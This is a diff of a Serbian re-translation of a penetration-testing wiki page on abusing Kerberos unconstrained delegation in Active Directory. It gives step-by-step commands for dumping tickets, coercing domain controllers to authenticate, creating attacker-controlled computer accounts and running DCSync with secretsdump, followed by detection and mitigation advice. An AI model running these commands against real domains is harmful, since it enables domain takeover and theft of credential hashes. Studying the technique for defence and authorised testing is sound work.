@@ -1,14 +1,14 @@
-# Unconstrained Delegation
+# <span class="translation-source-anchor" id="unconstrained-delegation"></span>Неограничена делегација
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Unconstrained delegation
+## <span class="translation-source-anchor" id="unconstrained-delegation-1"></span>Неограничена делегација
 
-Ovo je funkcija koju Domain Administrator može da podesi za bilo koji **Computer** unutar domena. Zatim, svaki put kada se **user prijavi** na Computer, **kopija TGT-a** tog user-a biće **poslata unutar TGS-a** koji obezbeđuje DC i **sačuvana u memoriji u LSASS-u**. Dakle, ako imate Administrator privilegije na mašini, moći ćete da **dump-ujete tikete i impersonirate user-e** na bilo kojoj mašini.
+Ово је функција коју администратор домена може да подеси за било који **рачунар** у домену. Затим, сваки пут када се **корисник пријави** на рачунар, **копија TGT-а** тог корисника биће **послата унутар TGS-а** који обезбеђује DC **и сачувана у меморији у LSASS-у**. Дакле, ако имате администраторске привилегије на рачунару, моћи ћете да **извучете тикете и имитирате кориснике** на било ком рачунару.
 
-Dakle, ako se domain admin prijavi na Computer sa aktiviranom funkcijom „Unconstrained Delegation“, a vi imate lokalne admin privilegije na toj mašini, moći ćete da dump-ujete tiket i impersonirate Domain Admin bilo gde (domain privesc).
+Дакле, ако се администратор домена пријави на рачунар са активираном функцијом „Unconstrained Delegation“, а ви имате локалне администраторске привилегије на том рачунару, моћи ћете да извучете тикет и имитирате администратора домена било где (ескалација привилегија у домену).
 
-Možete **pronaći Computer objekte sa ovim atributom** tako što ćete proveriti da li atribut [userAccountControl](<https://msdn.microsoft.com/en-us/library/ms680832(v=vs.85).aspx>) sadrži [ADS_UF_TRUSTED_FOR_DELEGATION](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>). To možete uraditi pomoću LDAP filtera ‘(userAccountControl:1.2.840.113556.1.4.803:=524288)’, što radi powerview:
+Можете **пронаћи објекте рачунара са овим атрибутом** тако што ћете проверити да ли атрибут [userAccountControl](<https://msdn.microsoft.com/en-us/library/ms680832(v=vs.85).aspx>) садржи [ADS_UF_TRUSTED_FOR_DELEGATION](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>). То можете да урадите помоћу LDAP филтера ‘(userAccountControl:1.2.840.113556.1.4.803:=524288)’, што и ради powerview:
 
 ```bash
 # List unconstrained computers
@@ -32,43 +32,43 @@ Rubeus.exe dump
 Rubeus.exe monitor /interval:10 [/filteruser:<username>] #Check every 10s for new TGTs
 ```
 
-Učitaj tiket Administratora (ili korisnika žrtve) u memoriju pomoću **Mimikatz** ili **Rubeus** za [**Pass the Ticket**](pass-the-ticket.md)**.**\
-Više informacija: [https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)<sup>[[2]](#references)</sup>\
-[**Više informacija o Unconstrained delegation u ired.team.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)<sup>[[2]](#references)[[3]](#references)</sup>
+Учитајте тикет администратора (или корисника-жртве) у меморију помоћу алатке **Mimikatz** или **Rubeus за** [**Pass the Ticket**](pass-the-ticket.md).\
+Више информација: [https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)<sup>[[2]](#references)</sup>\
+[**Више информација о неограниченој делегацији на ired.team.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)<sup>[[2]](#references)[[3]](#references)</sup>
 
-### **Prinudna autentifikacija**
+### <span class="translation-source-anchor" id="force-authentication"></span>**Изнуђивање аутентификације**
 
-Ako napadač uspe da **kompromituje računar kojem je dozvoljena „Unconstrained Delegation“**, mogao bi da **prevari** **server za štampanje** da se **automatski prijavi** na njega i **sačuva TGT** u memoriji servera.\
-Zatim bi napadač mogao da izvede **Pass the Ticket napad kako bi se lažno predstavio** kao računarski nalog servera za štampanje.
+Ако нападач успе да **компромитује рачунар на ком је дозвољена „Unconstrained Delegation“**, могао би да **превари** **сервер за штампање** да се **аутоматски пријави** на њега и **сачува TGT** у меморији сервера.\
+Затим би нападач могао да изведе **напад Pass the Ticket ради имитирања** налога рачунара сервера за штампање.
 
-Da bi se server za štampanje prijavio na bilo koju mašinu, možete da koristite [**SpoolSample**](https://github.com/leechristensen/SpoolSample):
+Да би се сервер за штампање пријавио на било који рачунар, можете да употребите [**SpoolSample**](https://github.com/leechristensen/SpoolSample):
 
 ```bash
 .\SpoolSample.exe <printmachine> <unconstrinedmachine>
 ```
 
-Ako je TGT od kontrolera domena, možete izvršiti [**DCSync napad**](acl-persistence-abuse/index.html#dcsync) i pribaviti sve hash vrednosti sa DC-a.\
-[**Više informacija o ovom napadu na ired.team.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)<sup>[[10]](#references)</sup>
+Ако је TGT од контролера домена, могли бисте да изведете [**DCSync напад**](acl-persistence-abuse/index.html#dcsync) и добијете све хешеве са DC-а.\
+[**Више информација о овом нападу на ired.team.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)<sup>[[10]](#references)</sup>
 
-Ovde pronađite druge načine da **iznudite autentifikaciju:**
+Овде пронађите друге начине за **изнуђивање аутентификације:**
 
 
 {{#ref}}
 printers-spooler-service-abuse.md
 {{#endref}}
 
-Radi i bilo koji drugi coercion primitive koji navede žrtvu da se autentifikuje putem **Kerberos** protokola na vaš host sa unconstrained delegation. U modernim okruženjima to često znači zamenu klasičnog PrinterBug toka sa **PetitPotam**, **DFSCoerce**, **ShadowCoerce**, **MS-EVEN** ili coercion-om zasnovanim na **WebClient/WebDAV**, u zavisnosti od toga koja RPC površina je dostupna.
+Ради и било који други механизам принуде који наведе жртву да се аутентификује помоћу **Kerberos-а** на вашем хосту са неограниченом делегацијом. У савременим окружењима то често значи замену класичног тока PrinterBug-а алатима **PetitPotam**, **DFSCoerce**, **ShadowCoerce**, **MS-EVEN** или механизмом принуде заснованим на **WebClient/WebDAV-у**, у зависности од тога која је RPC површина доступна.
 
-### Zloupotreba korisničkog/servisnog naloga sa unconstrained delegation
+### <span class="translation-source-anchor" id="abusing-a-userservice-account-with-unconstrained-delegation"></span>Злоупотреба корисничког/сервисног налога са неограниченом делегацијом
 
-Unconstrained delegation **nije ograničen samo na računarske objekte**. **Korisnički/servisni nalog** takođe može biti konfigurisan kao `TRUSTED_FOR_DELEGATION`. U tom slučaju, praktični uslov je da nalog mora da prima Kerberos servisne tikete za **SPN koji poseduje**.
+Неограничена делегација **није ограничена на објекте рачунара**. И **кориснички/сервисни налог** може бити конфигурисан са атрибутом `TRUSTED_FOR_DELEGATION`. У том случају, практични услов је да налог мора да прима Kerberos сервисне тикете за **SPN који поседује**.
 
-Ovo vodi do 2 veoma česta ofanzivna puta:
+To omogućava 2 veoma česta načina napada:
 
-1. Kompromitujete lozinku/hash **korisničkog naloga** sa unconstrained delegation, a zatim **dodate SPN** tom istom nalogu.
-2. Nalog već ima jedan ili više SPN-ova, ali jedan od njih pokazuje na **zastarelo/uklonjeno ime hosta**; ponovno kreiranje nedostajućeg **DNS A zapisa** dovoljno je da preotmete tok autentifikacije bez izmena skupa SPN-ova.<sup>[[8]](#references)</sup>
+1. Kompromitujete lozinku/heš **korisničkog naloga** sa neograničenom delegacijom, a zatim tom istom nalogu **dodate SPN** .
+2. Nalog već ima jedan ili više SPN-ova, ali jedan od njih upućuje na **zastarelo/isključeno ime hosta**; dovoljno je ponovo kreirati nedostajući **DNS A zapis** da biste preoteli tok autentifikacije, bez izmene skupa SPN-ova.<sup>[[8]](#references)</sup>
 
-Minimalni Linux tok:
+Minimalni tok rada na Linuxu:
 
 ```bash
 # 1) Find unconstrained-delegation users and their SPNs
@@ -96,17 +96,17 @@ KRB5CCNAME=DC1\\$@<DOMAIN_FQDN>_krbtgt@<DOMAIN_FQDN>.ccache \
   secretsdump.py -k -no-pass -just-dc <DOMAIN_FQDN>/ -dc-ip <DC_IP>
 ```
 
-Beleške:
+Notes:
 
-- Ovo je naročito korisno kada je principal sa **Unconstrained Delegation** nalog za **service account** i imate samo njegove akreditive, a ne i mogućnost izvršavanja koda na pridruženom hostu.
+- Ovo je naročito korisno kada je principal sa neograničenom delegacijom **servisni nalog** , a imate samo njegove akreditive, ne i mogućnost izvršavanja koda na hostu pridruženom domenu.
 - Ako ciljni korisnik već ima **zastareli SPN**, ponovno kreiranje odgovarajućeg **DNS zapisa** može biti manje upadljivo nego upisivanje novog SPN-a u AD.
-- Novije tradecraft tehnike usmerene na Linux koriste `addspn.py`, `dnstool.py`, `krbrelayx.py` i jednu coercion primitivu; ne morate da pristupite Windows hostu da biste dovršili lanac napada.
+- Novije tehnike usmerene na Linux koriste `addspn.py`, `dnstool.py`, `krbrelayx.py` i jedan mehanizam za iznuđivanje autentifikacije; za dovršetak ovog niza koraka nije potrebno pristupiti Windows hostu.
 
-### Zloupotreba Unconstrained Delegation pomoću računara koji je kreirao napadač
+### <span class="translation-source-anchor" id="abusing-unconstrained-delegation-with-an-attacker-created-computer"></span>Zloupotreba neograničene delegacije pomoću računara koji je napravio napadač
 
-Moderni domeni često imaju `MachineAccountQuota > 0` (podrazumevano 10), što svakom autentifikovanom principalu omogućava da kreira do N računarskih objekata. Ako imate i privilegiju tokena `SeEnableDelegationPrivilege` (ili ekvivalentna prava), možete podesiti da novokreirani računar bude pouzdan za Unconstrained Delegation i prikupljati dolazne TGT-ove sa privilegovanih sistema.<sup>[[1]](#references)</sup>
+Savremeni domeni često imaju `MachineAccountQuota > 0` (podrazumevano 10), što svakom autentifikovanom principalu omogućava da kreira do N računarskih objekata. Ako imate i privilegiju tokena `SeEnableDelegationPrivilege` (ili ekvivalentna prava), možete podesiti novokreirani računar tako da mu se veruje za neograničenu delegaciju i prikupljati dolazne TGT-ove sa privilegovanih sistema.<sup>[[1]](#references)</sup>
 
-Tok na visokom nivou:
+Ток на високом нивоу:
 
 1) Kreirajte računar koji kontrolišete
 
@@ -124,7 +124,7 @@ python3 dnstool.py -u '<DOMAIN>\\<FAKEHOST>$' -p '<Strong.Passw0rd>' \
   -dns-ip <DC_IP> <DC_FQDN>
 ```
 
-3) Omogućite Unconstrained Delegation na računaru koji kontroliše napadač
+3) Uključite neograničenu delegaciju na računaru pod kontrolom napadača
 
 ```bash
 # Requires SeEnableDelegationPrivilege (commonly held by domain admins or delegated admins)
@@ -132,9 +132,9 @@ python3 dnstool.py -u '<DOMAIN>\\<FAKEHOST>$' -p '<Strong.Passw0rd>' \
 bloodyAD -d <DOMAIN_FQDN> -u <USER> -p '<PASS>' --host <DC_FQDN> add uac '<FAKEHOST>$' -f TRUSTED_FOR_DELEGATION
 ```
 
-Zašto ovo funkcioniše: uz unconstrained delegation, LSA na računaru sa omogućenim delegiranjem kešira dolazne TGT-ove. Ako prevarite DC ili privilegovani server da se autentifikuje na vaš lažni host, njegov mašinski TGT će biti sačuvan i može se izvesti.
+Zašto ovo funkcioniše: uz neograničenu delegaciju, LSA na računaru sa omogućenom delegacijom kešira dolazne TGT-ove. Ako prevarite kontroler domena ili privilegovani server da se autentifikuje na vaš lažni host, njegov mašinski TGT će biti sačuvan i moći ćete da ga izvezete.
 
-4) Pokrenite krbrelayx u export režimu i pripremite Kerberos materijal
+4) Pokrenite krbrelayx u režimu izvoza i pripremite Kerberos materijal
 
 ```bash
 # Older labs often use RC4/NT hashes, but modern domains frequently negotiate AES for machine accounts.
@@ -145,7 +145,7 @@ python3 krbrelayx.py --aesKey <AES256_KEY> -dc-ip <DC_IP>
 python3 krbrelayx.py --krbpass '<Strong.Passw0rd>' --krbsalt '<CASE_SENSITIVE_SALT>' -dc-ip <DC_IP>
 ```
 
-5) Naterajte DC/servere da se autentifikuju na vašem lažnom hostu
+5) Iznudite autentifikaciju kontrolera domena/servera prema svom lažnom hostu
 
 ```bash
 # netexec (CME fork) coerce_plus module supports multiple coercion vectors
@@ -160,7 +160,7 @@ Got ticket for DC1$@DOMAIN.TLD [krbtgt@DOMAIN.TLD]
 Saving ticket in DC1$@DOMAIN.TLD_krbtgt@DOMAIN.TLD.ccache
 ```
 
-6) Upotrebite uhvaćeni TGT DC mašine za izvršavanje DCSync-a.
+6) Upotrebite uhvaćeni mašinski TGT kontrolera domena za DCSync
 
 ```bash
 # Create a krb5.conf for the realm (netexec helper)
@@ -176,38 +176,38 @@ KRB5CCNAME=DC1$@DOMAIN.TLD_krbtgt@DOMAIN.TLD.ccache \
   secretsdump.py -just-dc -k -no-pass <DOMAIN>/ -dc-ip <DC_IP>
 ```
 
-Beleške i zahtevi:
+Napomene i zahtevi:
 
-- `MachineAccountQuota > 0` omogućava kreiranje računara bez privilegija; u suprotnom su potrebna eksplicitna prava.
-- Za postavljanje `TRUSTED_FOR_DELEGATION` na računaru potreban je `SeEnableDelegationPrivilege` (ili domain admin).
-- Obezbedite razrešavanje imena ka vašem lažnom hostu (DNS A zapis) kako bi DC mogao da mu pristupi preko FQDN-a.
-- Prinuda zahteva odgovarajući vektor (PrinterBug/MS-RPRN, EFSRPC/PetitPotam, DFSCoerce, MS-EVEN itd.). Ako je moguće, onemogućite ih na DC-ovima.
-- Ako je nalog žrtve označen kao **„Nalog je osetljiv i ne može se delegirati“** ili je član grupe **Protected Users**, prosleđeni TGT neće biti uključen u servisnu kartu, pa ovaj lanac neće omogućiti dobijanje TGT-a koji se može ponovo upotrebiti.<sup>[[9]](#references)</sup>
-- Ako je **Credential Guard** omogućen na klijentu/serveru koji obavlja autentifikaciju, Windows blokira **Kerberos unconstrained delegation**, zbog čega vektori prinude koji bi inače bili ispravni mogu da zakažu sa stanovišta operatera.
+- `MachineAccountQuota > 0` omogućava kreiranje računara bez privilegija; u suprotnom su vam potrebna izričita prava.
+- Za podešavanje vrednosti `TRUSTED_FOR_DELEGATION` na računaru potrebna je privilegija `SeEnableDelegationPrivilege` (ili administratorska prava na domenu).
+- Obezbedite razrešavanje imena vašeg lažnog hosta (DNS A zapis) kako bi kontroler domena mogao da mu pristupi koristeći FQDN.
+- Za iznuđivanje je potreban odgovarajući vektor (PrinterBug/MS-RPRN, EFSRPC/PetitPotam, DFSCoerce, MS-EVEN itd.). Ako je moguće, onemogućite ih na kontrolerima domena.
+- Ako je nalog žrtve označen kao **„Nalog je osetljiv i ne može se delegirati”** ili je član grupe **Protected Users**, prosleđeni TGT neće biti uključen u servisni tiket, pa ovaj lanac neće omogućiti dobijanje TGT-a koji se može ponovo upotrebiti.<sup>[[9]](#references)</sup>
+- Ako je na klijentu/serveru koji obavlja autentifikaciju omogućen **Credential Guard** , Windows blokira **Kerberos neograničenu delegaciju**, zbog čega putevi prinude koji bi inače bili validni mogu da ne uspeju iz perspektive operatera.
 
 Ideje za detekciju i ojačavanje bezbednosti:
 
-- Generišite upozorenje za Event ID 4741 (kreiran je račun računara) i 4742/4738 (izmenjen je račun računara/korisnika) kada je postavljen UAC `TRUSTED_FOR_DELEGATION`.
+- Generišite upozorenje za događaj ID 4741 (kreiran je računarski nalog) i 4742/4738 (izmenjen je računarski/korisnički nalog) kada je postavljen UAC `TRUSTED_FOR_DELEGATION`.
 - Pratite neuobičajena dodavanja DNS A zapisa u zoni domena.
-- Pratite porast broja događaja 4768/4769 sa neočekivanih hostova i autentifikacije DC-ova ka hostovima koji nisu DC-ovi.
-- Ograničite `SeEnableDelegationPrivilege` na najmanji mogući skup, postavite `MachineAccountQuota=0` gde je to izvodljivo i onemogućite Print Spooler na DC-ovima. Sprovodite LDAP signing i channel binding.
+- Pratite nagli porast događaja 4768/4769 sa neočekivanih hostova i autentifikacije kontrolera domena na hostovima koji nisu kontroleri domena.
+- Ograničite `SeEnableDelegationPrivilege` na najmanji mogući broj korisnika, postavite `MachineAccountQuota=0` gde je to izvodljivo i onemogućite Print Spooler na kontrolerima domena. Nametnite potpisivanje LDAP-a i povezivanje kanala.
 
-### Ublažavanje
+### <span class="translation-source-anchor" id="mitigation"></span>Ублажавање ризика
 
-- Ograničite DA/Admin prijavljivanja na određene servise.
-- Za privilegovane naloge postavite opciju „Nalog je osetljiv i ne može se delegirati“.
+- Ograničite prijavljivanje DA/Admin naloga na određene servise
+- Za privilegovane naloge postavite opciju „Nalog je osetljiv i ne može se delegirati”.
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [HTB: Delegate — kredencijali SYSVOL-a → Targeted Kerberoast → Unconstrained Delegation → DCSync do DA](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
+- [1] [HTB: Delegate — SYSVOL akreditivi → ciljano Kerberoast napadanje → neograničena delegacija → DCSync do DA](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
 - [2] [harmj0y – S4U2Pwnage](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)
 - [3] [ired.team – Kompromitovanje domena putem neograničene delegacije](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)
 - [4] [krbrelayx](https://github.com/dirkjanm/krbrelayx)
 - [5] [Impacket addcomputer.py](https://github.com/fortra/impacket)
 - [6] [BloodyAD](https://github.com/CravateRouge/bloodyAD)
-- [7] [netexec (CME fork)](https://github.com/Pennyw0rth/NetExec)
-- [8] [Praetorian – Unconstrained Delegation u Active Directory-ju](https://www.praetorian.com/blog/unconstrained-delegation-active-directory/)
+- [7] [netexec (fork CME-a)](https://github.com/Pennyw0rth/NetExec)
+- [8] [Praetorian – Neograničena delegacija u Active Directory-ju](https://www.praetorian.com/blog/unconstrained-delegation-active-directory/)
 - [9] [Microsoft Learn – Bezbednosna grupa Protected Users](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/protected-users-security-group)
-- [10] [ired.team – Kompromitovanje domena preko DC print servera i Kerberos delegacije](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)
+- [10] [ired.team – Kompromitovanje domena putem servera za štampanje kontrolera domena i Kerberos delegacije](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)
 
 {{#include ../../banners/hacktricks-training.md}}
